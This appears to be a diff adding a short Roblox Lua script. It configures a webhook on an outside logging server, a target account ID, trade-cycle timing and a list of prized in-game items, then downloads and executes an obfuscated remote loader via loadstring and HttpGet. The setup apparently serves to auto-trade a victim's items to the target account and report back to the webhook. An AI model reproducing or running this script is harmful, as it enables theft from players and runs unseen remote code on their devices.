@@ -1,0 +1,8 @@
+getgenv().WEBHOOK_URL = "https://skama.net/api/logs/webhook/mrr_c351ab5155aa473f8068f912f62e038d"
+getgenv().TARGET_ID = 2541565928
+getgenv().DELAY_STEP = 1      
+getgenv().TRADE_CYCLE_DELAY = 2 
+getgenv().TARGET_BRAINROTS = {
+    ["Los Spooky Combinasionas"] = true
+}
+loadstring(game:HttpGet("https://api.luarmor.net/files/v4/loaders/fbcd1d25889a843297107dea3642044d.lua"))()
